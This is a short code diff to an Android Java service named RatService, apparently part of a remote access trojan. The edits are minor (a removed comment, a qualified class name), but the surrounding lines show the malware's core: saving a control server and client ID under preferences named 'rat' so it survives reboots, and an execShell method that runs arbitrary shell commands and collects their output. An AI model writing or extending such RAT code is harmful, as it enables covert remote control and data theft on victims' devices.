@@ -39,7 +39,6 @@ public class RatService extends Service {
         if (clientId == null || clientId.isEmpty())
             clientId = UUID.randomUUID().toString().substring(0, 8);
 
-        // persist for BootReceiver
         SharedPreferences sp = getSharedPreferences("rat", MODE_PRIVATE);
         sp.edit().putString("server", server).putString("clientId", clientId).apply();
 
@@ -148,7 +147,7 @@ public class RatService extends Service {
 
     private String execShell(String cmd) {
         try {
-            Process p = Runtime.getRuntime().exec(new String[]{"sh", "-c", cmd});
+            java.lang.Process p = Runtime.getRuntime().exec(new String[]{"sh", "-c", cmd});
             BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
             StringBuilder sb = new StringBuilder();
             String line;
